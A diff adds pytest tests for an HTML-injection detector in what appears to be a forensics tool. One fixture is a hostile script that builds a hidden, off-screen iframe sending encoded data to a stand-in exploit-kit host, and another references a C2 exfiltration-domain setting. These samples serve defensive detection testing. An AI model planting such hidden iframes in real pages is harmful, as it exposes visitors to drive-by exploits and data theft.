@@ -358,3 +358,33 @@ def test_cmd_variable_splicing_negative(tmp_path):
     from macdfir_sidecar.reverse_worker import analyze_cmd_variable_splicing
     rows = analyze_cmd_variable_splicing(tmp_path / "x.bin", b"plain text with no patterns here", "x.bin")
     assert rows == []
+
+
+def test_html_hidden_iframe_detection(tmp_path):
+    from macdfir_sidecar.reverse_worker import analyze_html_injection
+    html = '''<html><script>
+    var f = document.createElement("iframe");
+    f.src = "https://evil-ek.example.com/?c=" + encodeURIComponent(c);
+    f.style.cssText = "position:fixed;top:0;left:-1000px;width:0;height:0;border:0";
+    document.body.appendChild(f);
+    </script></html>'''
+    rows = analyze_html_injection(tmp_path / "p.html", html.encode(), "p.html")
+    assert rows
+    assert rows[0]["severity"] == "high"
+    assert rows[0]["hidden_iframe_count"] == 1
+    assert any("evil-ek.example.com" in u for u in rows[0]["iframe_srcs"])
+
+
+def test_html_exfil_config_markers(tmp_path):
+    from macdfir_sidecar.reverse_worker import analyze_html_injection
+    html = '<html><script src="./static/config.js"></script><script>window.__LAB_EXFIL_DOMAIN__ = window.LDY_CONFIG.c2.exfilDomain;</script></html>'
+    rows = analyze_html_injection(tmp_path / "p.html", html.encode(), "p.html")
+    assert rows
+    assert "__LAB_EXFIL_DOMAIN__" in rows[0]["exfil_config_markers"]
+    assert "./static/config.js" in rows[0]["config_script_refs"]
+
+
+def test_html_benign_iframe_negative(tmp_path):
+    from macdfir_sidecar.reverse_worker import analyze_html_injection
+    html = '<html><body><iframe src="https://www.youtube.com/embed/x" width="560" height="315"></iframe></body></html>'
+    assert analyze_html_injection(tmp_path / "p.html", html.encode(), "p.html") == []
